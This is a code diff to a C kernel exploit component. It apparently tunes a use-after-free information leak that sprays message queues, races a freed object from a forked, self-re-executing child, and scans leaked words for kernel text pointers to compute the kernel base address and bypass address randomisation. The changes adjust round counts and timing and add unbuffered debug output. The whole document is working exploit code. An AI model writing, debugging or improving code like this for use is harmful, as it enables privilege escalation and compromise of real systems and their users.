@@ -17,7 +17,8 @@
 #define PL      0x1a0
 #define NODE_PL (0x120 - 0x30)
 #define ROUNDS  30
-#define ROUNDS_OUTER 8
+#define ROUNDS_OUTER 6
+#define P(...) do { printf(__VA_ARGS__); fflush(stdout); } while (0)
 
 struct mb { long t; unsigned char m[PL]; };
 static int q[NQ];
@@ -59,7 +60,6 @@ static void *thr(void *a)
 
 	if (timer_create(CLOCK_THREAD_CPUTIME_ID, &sev, &t) == 0)
 		timer_settime(t, 0, &its, NULL);
-
 	execve("/proc/self/exe", argv, envp);
 	return NULL;
 }
@@ -74,15 +74,19 @@ static int one_round(unsigned char v, int *hitq, unsigned char *out)
 	if (p < 0) return -1;
 	if (p == 0) {
 		pthread_t th;
-		if (pthread_create(&th, NULL, thr, NULL) == 0)
+		if (pthread_create(&th, NULL, thr, NULL) != 0)
+			P("98260: pthread_create %s\n", strerror(errno));
+		else
 			pthread_join(th, NULL);
 		_exit(0);
 	}
 
-	usleep(1500);
-	for (r = 0; r < ROUNDS; r++) spray_put(v);
+	for (r = 0; r < ROUNDS; r++) {
+		spray_put(v);
+		usleep(300);
+	}
 
-	for (r = 0; r < 200; r++) {
+	for (r = 0; r < 100; r++) {
 		if (waitpid(p, NULL, WNOHANG) == p) break;
 		usleep(10000);
 	}
@@ -107,33 +111,38 @@ static int one_round(unsigned char v, int *hitq, unsigned char *out)
 uint64_t uaf_leak_base(void)
 {
 	unsigned char *out = malloc(PL);
-	int hit, i, r, o;
+	int hit, i, r, o, rc;
 	uint64_t w, cand;
 
+	setvbuf(stdout, NULL, _IONBF, 0);
 	if (!out) return 0;
-	if (spray_open()) { printf("98260: msgget %s\n", strerror(errno)); return 0; }
+	rc = spray_open();
+	P("98260: spray %s\n", rc ? strerror(errno) : "ready");
+	if (rc) return 0;
 
 	for (r = 0; r < ROUNDS_OUTER; r++) {
 		hit = -1;
 		memset(out, 0, PL);
+		P("98260: round %d\n", r);
 		o = one_round((unsigned char)(0x41 + r), &hit, out);
-		if (o < 0) { printf("98260: fork %s\n", strerror(errno)); break; }
-		if (!o) { printf("98260: r%d no hit\n", r); continue; }
+		if (o < 0) { P("98260: fork %s\n", strerror(errno)); break; }
+		if (!o) { P("98260: r%d no hit\n", r); continue; }
 
-		printf("98260: r%d HIT q=%d\n", r, hit);
+		P("98260: r%d HIT q=%d\n", r, hit);
 		for (i = 0; i < PL; i += 8) {
 			memcpy(&w, out + i, 8);
 			if ((w >> 40) != 0xffffff) continue;
-			printf("  +0x%03x %016llx\n", i, (unsigned long long)w);
+			P("  +0x%03x %016llx\n", i, (unsigned long long)w);
 			for (o = 0; text_off[o].n; o++) {
 				cand = w - text_off[o].off;
 				if ((cand & 0x1fffff) || cand < 0xffffffc000000000ULL ||
 				    cand > 0xffffffc0c0000000ULL) continue;
-				printf("98260: base cand %llx via %s\n",
-				       (unsigned long long)cand, text_off[o].n);
+				P("98260: base cand %llx via %s\n",
+				  (unsigned long long)cand, text_off[o].n);
 				return cand;
 			}
 		}
 	}
+	P("98260: leak end\n");
 	return 0;
 }
